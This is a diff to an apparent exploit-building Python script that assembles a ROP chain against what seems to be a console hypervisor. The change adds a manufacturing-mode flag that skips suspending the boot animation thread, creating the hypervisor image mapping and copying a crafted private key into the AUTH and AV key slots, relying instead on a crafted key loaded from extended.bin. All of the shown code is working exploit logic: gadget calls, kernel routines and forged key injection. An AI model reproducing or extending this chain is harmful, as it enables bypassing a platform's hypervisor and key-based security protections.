@@ -90,13 +90,14 @@ class Builder:
         return b"".join(struct.pack(">I", w) for w in self.words)
 
 
-def build_chain_words(DATA):
+def build_chain_words(DATA, mfg_mode=False):
     b = Builder()
 
-    # Suspend the boot animation thread.
-    g_rest31(b, ANIP_BOOTANIM_THREAD - LWZ_DISP, GADGETS["mr_r3_r31"])
-    g_mr_r3_r31(b, GADGETS["lwz_r3"], GADGETS["cf_dispatch"])
-    g_cf_dispatch(b, FUNCS["KeSuspendThread"], GADGETS["cf_dispatch"])
+    if not mfg_mode:
+        # Suspend the boot animation thread.
+        g_rest31(b, ANIP_BOOTANIM_THREAD - LWZ_DISP, GADGETS["mr_r3_r31"])
+        g_mr_r3_r31(b, GADGETS["lwz_r3"], GADGETS["cf_dispatch"])
+        g_cf_dispatch(b, FUNCS["KeSuspendThread"], GADGETS["cf_dispatch"])
 
     # Move this thread to hardware thread 0.
     # Preload KeSetAffinityThread's r4/r5 and call GetCurrentThreadR11 through
@@ -162,50 +163,52 @@ def build_chain_words(DATA):
         r7=0,
     )
 
-    # Copy HV image info.
-    m_call_func(
-        b,
-        FUNCS["memcpy"],
-        r3=TEMP_VA,
-        r4=DATA["iptv_hv_image_info"],
-        r5=BLOB_SIZES["iptv_hv_image_info"],
-    )
+    # Manufacturing mode uses the crafted AV key Phase1 loaded from
+    # extended.bin.  The retail path must instead obtain slot 8 and set it.
+    if not mfg_mode:
+        # Copy HV image info.
+        m_call_func(
+            b,
+            FUNCS["memcpy"],
+            r3=TEMP_VA,
+            r4=DATA["iptv_hv_image_info"],
+            r5=BLOB_SIZES["iptv_hv_image_info"],
+        )
 
-    # Create the hypervisor image mapping.
-    m_call_func(
-        b,
-        FUNCS["HvxCreateImageMapping"],
-        r3=1,
-        r4=TEMP_PHYS,
-        r5=ATTU_IMAGE_SIZE,
-        r6=ATTU_IMAGE_SIZE,
-    )
+        # Create the hypervisor image mapping.
+        m_call_func(
+            b,
+            FUNCS["HvxCreateImageMapping"],
+            r3=1,
+            r4=TEMP_PHYS,
+            r5=ATTU_IMAGE_SIZE,
+            r6=ATTU_IMAGE_SIZE,
+        )
 
-    # Copy the crafted CRT key.
-    m_call_func(
-        b,
-        FUNCS["memcpy"],
-        r3=TEMP_VA,
-        r4=DATA["iptv_priv_key"],
-        r5=BLOB_SIZES["iptv_priv_key"],
-    )
+        # Copy the crafted CRT key.
+        m_call_func(
+            b,
+            FUNCS["memcpy"],
+            r3=TEMP_VA,
+            r4=DATA["iptv_priv_key"],
+            r5=BLOB_SIZES["iptv_priv_key"],
+        )
 
-    # Set the AUTH and AV keyslots.
-    m_call_func(
-        b,
-        FUNCS["HvxKeysExSetKey"],
-        r3=AUTH_KEY,
-        r4=TEMP_PHYS + KEY_SLOT,
-        r5=KEY_SLOT,
-    )
-    m_call_func(
-        b,
-        FUNCS["HvxKeysExSetKey"],
-        r3=AV_KEY,
-        r4=TEMP_PHYS,
-        r5=KEY_SLOT,
-    )
-
+        # Set the AUTH and AV keyslots.
+        m_call_func(
+            b,
+            FUNCS["HvxKeysExSetKey"],
+            r3=AUTH_KEY,
+            r4=TEMP_PHYS + KEY_SLOT,
+            r5=KEY_SLOT,
+        )
+        m_call_func(
+            b,
+            FUNCS["HvxKeysExSetKey"],
+            r3=AV_KEY,
+            r4=TEMP_PHYS,
+            r5=KEY_SLOT,
+        )
     # Copy the controlled input.
     m_call_func(
         b,
@@ -229,7 +232,7 @@ def build_chain_words(DATA):
     return b
 
 
-def build_data_and_chain(base, file_path=XELL_PATH):
+def build_data_and_chain(base, file_path=XELL_PATH, mfg_mode=False):
     """Return the shared data segment and ROP chain for the HFS+ target."""
     data_bytes, A = build_data_segment(base, file_path)
     names = [
@@ -240,5 +243,5 @@ def build_data_and_chain(base, file_path=XELL_PATH):
         "old_affinity",
     ]
     DATA = {name: A["_" + name] for name in names}
-    b = build_chain_words(DATA)
+    b = build_chain_words(DATA, mfg_mode=mfg_mode)
     return data_bytes, b.to_bytes()
